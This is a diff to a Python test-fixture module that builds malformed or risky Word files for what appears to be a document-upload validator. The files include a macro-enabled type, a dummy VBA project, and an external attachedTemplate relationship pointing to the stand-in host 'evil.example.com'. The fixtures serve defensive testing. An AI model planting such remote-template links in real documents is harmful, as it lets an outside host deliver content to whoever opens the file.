@@ -161,6 +161,70 @@ def _rewrite_zip_entry(data: bytes, entry_name: str, new_content: bytes) -> byte
     return out_buffer.getvalue()
 
 
+_MAIN_DOCUMENT_CONTENT_TYPE = (
+    "application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"
+)
+
+
+def _rewrite_main_content_type(new_content_type: str) -> bytes:
+    base = build_valid_docx_bytes()
+    with io.BytesIO(base) as buffer, zipfile.ZipFile(buffer) as zf:
+        content_types = zf.read("[Content_Types].xml").decode()
+    rewritten = content_types.replace(_MAIN_DOCUMENT_CONTENT_TYPE, new_content_type)
+    return _rewrite_zip_entry(base, "[Content_Types].xml", rewritten.encode())
+
+
+def build_docm_bytes() -> bytes:
+    return _rewrite_main_content_type("application/vnd.ms-word.document.macroEnabled.main+xml")
+
+
+def build_dotx_bytes() -> bytes:
+    return _rewrite_main_content_type(
+        "application/vnd.openxmlformats-officedocument.wordprocessingml.template.main+xml"
+    )
+
+
+def _add_zip_entry(data: bytes, entry_name: str, content: bytes) -> bytes:
+    in_buffer = io.BytesIO(data)
+    out_buffer = io.BytesIO()
+    with (
+        zipfile.ZipFile(in_buffer) as src,
+        zipfile.ZipFile(out_buffer, "w", zipfile.ZIP_DEFLATED) as dst,
+    ):
+        for item in src.infolist():
+            dst.writestr(item, src.read(item.filename))
+        dst.writestr(entry_name, content)
+    return out_buffer.getvalue()
+
+
+def build_docx_with_macro_bytes() -> bytes:
+    base = build_valid_docx_bytes()
+    return _add_zip_entry(base, "word/vbaProject.bin", b"\x00" * 16)
+
+
+def build_docx_with_external_relationship_bytes() -> bytes:
+    base = build_valid_docx_bytes()
+    with io.BytesIO(base) as buffer, zipfile.ZipFile(buffer) as zf:
+        rels = zf.read("word/_rels/document.xml.rels").decode()
+    attached_template_rel_type = (
+        "http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate"
+    )
+    external_relationship = (
+        f'<Relationship Id="rIdExternal" Type="{attached_template_rel_type}" '
+        'Target="http://evil.example.com/template.dotx" TargetMode="External"/>'
+    )
+    rewritten = rels.replace("</Relationships>", external_relationship + "</Relationships>")
+    return _rewrite_zip_entry(base, "word/_rels/document.xml.rels", rewritten.encode())
+
+
+def build_docx_with_no_text_bytes() -> bytes:
+    document = docx.Document()
+    document.add_paragraph("   ")
+    buffer = io.BytesIO()
+    document.save(buffer)
+    return buffer.getvalue()
+
+
 def build_docx_with_xxe_payload() -> bytes:
     base = build_valid_docx_bytes()
     with io.BytesIO(base) as buffer, zipfile.ZipFile(buffer) as zf:
